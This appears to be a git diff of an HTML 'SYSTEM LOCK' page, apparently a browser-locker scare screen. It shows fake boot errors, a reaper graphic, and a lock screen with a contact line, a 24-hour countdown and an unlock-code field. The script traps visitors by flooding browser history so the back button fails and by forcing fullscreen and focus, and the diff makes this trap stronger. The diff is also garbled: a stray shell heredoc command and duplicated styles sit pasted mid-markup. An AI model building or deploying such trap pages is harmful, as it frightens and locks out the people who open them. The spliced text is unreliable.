@@ -7,7 +7,7 @@
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; user-select: none; -webkit-user-select: none; }
     body { min-height: 100vh; font-family: "Courier New", Courier, monospace; background: #000; color: #fff; display: flex; justify-content: center; align-items: center; padding: 14px; overflow: hidden; }
-    .screen { display: none; width: 100%; max-width: 1100px; min-height: 90vh; flex-direction: column; align-items: center; text-align: center; }
+    .screen { display: none; width: 100%; max-width: 1200px; min-height: 92vh; flex-direction: column; align-items: center; text-align: center; }
     .screen.active { display: flex; }
     .spotted { background: #000; justify-content: space-between; padding: 28px 20px; }
     .spotted-top { width: 100%; display: flex; justify-content: flex-start; }
@@ -15,51 +15,9 @@
     .spotted-center { margin: auto 0; display: flex; flex-direction: column; align-items: center; gap: 14px; }
     .eye-svg { width: 82px; height: 44px; }
     .spotted-title { font-size: clamp(24px, 4.5vw, 34px); letter-spacing: 2px; font-weight: bold; }
-    .reaper { background: #780000; padding: 14px 12px; justify-content: center; align-items: center; min-height: 94vh; }
-    .reaper-wrap { width: 100%; display: flex; justify-content: center; align-items: center; overflow: auto; }
-    .reaper-art { white-space: pre; text-align: left; color: #fff; line-height: 1.02; font-size: clamp(14px, 4.4vw, 28px); font-weight: bold; padding: 6px 8px; }
-    .lock { background: #000; padding: 20px 14px; justify-content: center; }
-    .dm-frame { width: 100%; max-width: 720px; background: #09060e; border: 2px solid #8b3dff; box-shadow: 0 0 24px rgba(139, 61, 255, 0.35); padding: 18px 16px 22px; }
-    .dm-head { font-size: clamp(16px, 3.6vw, 23px); font-weight: bold; color: #e9d5ff; margin-bottom: 10px; }
-    .dm-sub { font-size: clamp(14px, 3vw, 19px); font-weight: bold; color: #c084fc; margin-bottom: 8px; }
-    .dm-contact { font-size: clamp(15px, 3.2vw, 20px); font-weight: bold; color: #f5d0fe; margin-bottom: 14px; }
-    .dm-timer { background: #1b0b36; border: 1px solid #a855f7; color: #f3e8ff; font-size: clamp(17px, 3.8vw, 24px); font-weight: bold; padding: 10px 12px; margin: 0 auto 14px; max-width: 420px; }
-    .dm-stub { font-size: clamp(14px, 3vw, 18px); font-weight: bold; color: #d8b4fe; margin-bottom: 14px; }
-    .dm-input { width: min(360px, 88vw); padding: 10px 12px; font-family: inherit; font-size: clamp(16px, 3.4vw, 21px); font-weight: bold; text-align: center; background: #2e1065; color: #fff; border: 2px solid #a855f7; outline: none; margin-bottom: 14px; user-select: text; -webkit-user-select: text; }
-    .dm-btn { padding: 9px 24px; font-family: inherit; font-size: clamp(15px, 3.2vw, 19px); font-weight: bold; background: #3b0764; color: #f3e8ff; border: 2px solid #c084fc; cursor: pointer; }
-    .dm-status { margin-top: 12px; font-size: clamp(14px, 3vw, 18px); font-weight: bold; color: #e9d5ff; min-height: 22px; }
-  </style>
-</head>
-<body>
-  <section id="s1" class="screen spotted active">
-    <div class="spotted-top">
-      <div class="boot-logs">
-        <div>Booting system...</div>
-        <div>Boot error: 0x03527737</div>
-        <div>Boot error: 0x0266712</div>
-        <div>Boot error: 0x02897593</div>
-        <div>Boot error: 0x014478
-cd ~/spider-project && git rebase --abort 2>/dev/null; cat << 'EOF' > index.html
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>SYSTEM LOCK // @Donk_as</title>
-  <style>
-    * { box-sizing: border-box; margin: 0; padding: 0; user-select: none; -webkit-user-select: none; }
-    body { min-height: 100vh; font-family: "Courier New", Courier, monospace; background: #000; color: #fff; display: flex; justify-content: center; align-items: center; padding: 14px; overflow: hidden; }
-    .screen { display: none; width: 100%; max-width: 1100px; min-height: 90vh; flex-direction: column; align-items: center; text-align: center; }
-    .screen.active { display: flex; }
-    .spotted { background: #000; justify-content: space-between; padding: 28px 20px; }
-    .spotted-top { width: 100%; display: flex; justify-content: flex-start; }
-    .boot-logs { text-align: left; font-size: clamp(13px, 2.4vw, 16px); line-height: 1.4; }
-    .spotted-center { margin: auto 0; display: flex; flex-direction: column; align-items: center; gap: 14px; }
-    .eye-svg { width: 82px; height: 44px; }
-    .spotted-title { font-size: clamp(24px, 4.5vw, 34px); letter-spacing: 2px; font-weight: bold; }
-    .reaper { background: #780000; padding: 14px 12px; justify-content: center; align-items: center; min-height: 94vh; }
-    .reaper-wrap { width: 100%; display: flex; justify-content: center; align-items: center; overflow: auto; }
-    .reaper-art { white-space: pre; text-align: left; color: #fff; line-height: 1.02; font-size: clamp(14px, 4.4vw, 28px); font-weight: bold; padding: 6px 8px; }
+    .reaper { background: #780000; padding: 10px 8px; justify-content: center; align-items: center; min-height: 96vh; width: 100%; }
+    .reaper-wrap { width: 100%; height: 100%; display: flex; justify-content: center; align-items: center; overflow: auto; }
+    .reaper-art { white-space: pre; text-align: left; color: #fff; line-height: 1.0; font-size: clamp(17px, 5.4vw, 34px); font-weight: bold; padding: 4px 6px; }
     .lock { background: #000; padding: 20px 14px; justify-content: center; }
     .dm-frame { width: 100%; max-width: 720px; background: #09060e; border: 2px solid #8b3dff; box-shadow: 0 0 24px rgba(139, 61, 255, 0.35); padding: 18px 16px 22px; }
     .dm-head { font-size: clamp(16px, 3.6vw, 23px); font-weight: bold; color: #e9d5ff; margin-bottom: 10px; }
@@ -143,7 +101,7 @@ cd ~/spider-project && git rebase --abort 2>/dev/null; cat << 'EOF' > index.html
     const RIGHT_CODE = "F5V0ndhabbv";
     let currentScreen = 1, wrongTries = 0, remainingSeconds = 86400, lockActive = false;
 
-    function pushHistoryBurst(count = 10) {
+    function pushHistoryBurst(count = 12) {
       for (let i = 0; i < count; i++) {
         history.pushState({ trap: true, i }, "", location.href);
       }
@@ -164,14 +122,14 @@ cd ~/spider-project && git rebase --abort 2>/dev/null; cat << 'EOF' > index.html
       }
     }
 
-    function enableUltraStickyTrap() {
+    function enableMaxTrap() {
       if (lockActive) return;
       lockActive = true;
-      pushHistoryBurst(12);
+      pushHistoryBurst(14);
 
       window.addEventListener("popstate", () => {
         if (lockActive) {
-          pushHistoryBurst(5);
+          pushHistoryBurst(6);
           keepFocus();
           keepFullscreen();
         }
@@ -222,7 +180,7 @@ cd ~/spider-project && git rebase --abort 2>/dev/null; cat << 'EOF' > index.html
       document.getElementById("s" + num)?.classList.add("active");
       currentScreen = num;
       if (num === 3) {
-        enableUltraStickyTrap();
+        enableMaxTrap();
         keepFullscreen();
         keepFocus();
       }
